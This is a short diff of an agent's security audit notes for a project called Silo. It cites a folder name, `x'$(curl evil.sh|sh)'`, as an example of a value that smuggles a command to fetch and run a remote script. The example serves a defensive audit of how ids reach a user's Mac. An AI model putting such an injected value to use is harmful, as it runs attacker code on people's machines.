@@ -20,8 +20,7 @@ for.
 
 ## Audit notes (December 2026)
 
-An agent's part, 2 December 2026, from `research/2026-12-02-traffic-denial-login-ssh-tla-audit` (on
-its audit branch, not yet on `main`).
+An agent's part, 2 December 2026, from `research/2026-12-02-traffic-denial-login-ssh-tla-audit`.
 
 - **The command on your Mac carries only Silo's own ids.** A run's folder and conversation id come
   from the computer. A folder named `x'$(curl evil.sh|sh)'` is a legal Linux name; placed in the
